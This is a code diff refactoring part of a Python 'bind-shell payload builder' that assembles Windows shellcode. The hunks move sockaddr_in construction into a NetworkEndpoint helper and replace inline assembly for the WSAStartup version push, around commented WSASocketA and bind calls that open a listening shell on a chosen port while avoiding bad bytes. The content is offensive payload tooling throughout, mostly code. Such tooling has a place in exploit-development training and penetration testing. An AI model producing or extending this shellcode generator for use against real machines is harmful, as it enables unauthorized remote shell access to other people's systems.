@@ -1,9 +1,9 @@
 """Bind-shell payload builder."""
 
 from shellcode.payload_utils import (
+    NetworkEndpoint,
     flatten_asm,
     format_shellcode_asm,
-    to_network_endpoint_bytes,
 )
 from shellcode.shellcode_helper import ShellcodeHelper
 
@@ -84,12 +84,9 @@ def bind_shellcode(bind_port, breakpoint=0, bad_bytes=None):
     #    struct  in_addr sin_addr;
     #    char    sin_zero[8];
     #  };
-    sin_family = 0x02 # AF_INET
-    sin_addr_bytes, sin_port_bytes = to_network_endpoint_bytes("0.0.0.0", bind_port)
+    endpoint = NetworkEndpoint.from_address("0.0.0.0", bind_port, bad_bytes)
+    endpoint.report(f"Bind endpoint 0.0.0.0:{bind_port}")
 
-    sockaddr_in_data = int.to_bytes(sin_family, 2, "little") # 2 bytes sin_family
-    sockaddr_in_data += sin_port_bytes # 2 bytes sin_port
-    sockaddr_in_data += sin_addr_bytes # 4 bytes sin_addr 0.0.0.0, this can also be left out in the case of 0.0.0.0
     # we ignore the sin_zero because 0s are taken care of in function get_clear_variables()
 
     asm = [
@@ -125,9 +122,7 @@ def bind_shellcode(bind_port, breakpoint=0, bad_bytes=None):
         #  [out] LPWSADATA lpWSAData);
         "   call_wsastartup:                    ",
         var.push_var_address(v_lp_wsa_data),        # lpWSAData: push the reserved variable address of the lpWSAData structure
-        "       xor eax, eax                    ;",
-        "       mov ax, 0x0202                  ;",
-        "       push eax                        ;", # wVersionRequired: initialize winsock with version 2.2
+        var.push_word(0x0202),                      # wVersionRequired: initialize winsock with version 2.2
         var.call_function(f_wsastartup),            # call WSAStartup, ignore return value in EAX
 
         # SOCKET WSAAPI WSASocketA(
@@ -152,7 +147,7 @@ def bind_shellcode(bind_port, breakpoint=0, bad_bytes=None):
         var.write_var(v_socket, "eax"),             # save the returned socket in EAX to the variable socket
 
         "   set_data_of_sockin:                     ",
-        var.set_variable_data(v_sockaddr_in, sockaddr_in_data), # copy the prepared sockaddr_in_data into the variable
+        var.set_variable_data(v_sockaddr_in, endpoint.sockaddr_in_data), # copy the prepared sockaddr_in_data into the variable
 
         # int WSAAPI bind(
         #  [in] SOCKET         s,
